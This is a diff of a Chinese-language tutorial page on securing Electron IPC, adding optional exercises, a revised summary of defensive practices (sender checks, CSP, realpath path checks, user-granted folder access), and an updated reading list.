@@ -186,20 +840,31 @@ node lessons/stage-5/5-16-electron-ipc/examples/observe.mjs
 
 <Command step={3} title="打开桌面示例" command="pnpm lesson demo 5.16" />
 
+选做，不判题：
+
+- 记住授权：把「编号 → 路径」存进 `userData` 下的一个文件，启动时重新 `realpath`，不存在的丢掉。界面上列出已授权的文件夹，能逐个撤销。
+- 用 `MessageChannelMain` 把「三种消息」一节的分块读取接到窗口里，页面显示进度，可以取消。
+- 加一个列出文件夹内容的方法，同样按编号授权，以点开头的不列出来。保存时带上读到的修改时间，文件被别人改过就先提示。
+
 ## 小结
 
-- 页面负责交互，preload 暴露最小业务接口，主进程保管本地能力。
-- 在 IPC 处理器内先核对窗口、主框架、精确地址，再根据登记 ID 读取固定路径。
-- 普通对象可承载业务成功或拒绝，通信异常由调用侧单独处理。
+- 页面当成不可信的来写。隔离选项只挡住直接用 Node，其余要靠窄接口、发送方核对、路径策略和 CSP 叠起来。
+- CSP 管加载资源，不管 WebRTC、跳转和域名查询，这几个出口在主进程里关。
+- 预加载交出具体的方法，主进程核对发送方和参数，页面只收到内容、编号和错误码。
+- 判断路径先看文字，再用 `realpath` 看磁盘，按一段一段的名字比较。以点开头的默认拒绝，不靠名单。
+- 授权由用户在系统选择框里给出，主进程保管真实路径和目录的身份，撤销或改名后编号立即失效。
+- 能写文件就可能等于能执行命令，写入前由主进程弹框，让用户看清完整路径再同意，路径里不收看不见的字符。路径策略也管不住子进程。
 
 ## 延伸阅读
 
 <ReadingList
   links={[
-    { title: 'Electron：进程模型', href: 'https://www.electronjs.org/docs/latest/tutorial/process-model' },
-    { title: 'Electron：上下文隔离', href: 'https://www.electronjs.org/docs/latest/tutorial/context-isolation' },
-    { title: 'Electron：IPC 指南', href: 'https://www.electronjs.org/docs/latest/tutorial/ipc' },
     { title: 'Electron：安全指南', href: 'https://www.electronjs.org/docs/latest/tutorial/security' },
-    { title: 'Electron：ipcMain API', href: 'https://www.electronjs.org/docs/latest/api/ipc-main' },
+    { title: 'Electron：进程模型', href: 'https://www.electronjs.org/docs/latest/tutorial/process-model' },
+    { title: 'Electron：IPC 指南', href: 'https://www.electronjs.org/docs/latest/tutorial/ipc' },
+    { title: 'Electron：protocol API', href: 'https://www.electronjs.org/docs/latest/api/protocol' },
+    { title: 'Electron：消息端口', href: 'https://www.electronjs.org/docs/latest/tutorial/message-ports' },
+    { title: 'W3C：Content Security Policy Level 3', href: 'https://www.w3.org/TR/CSP3/' },
+    { title: 'MDN：内容安全策略', href: 'https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Guides/CSP' },
   ]}
 />
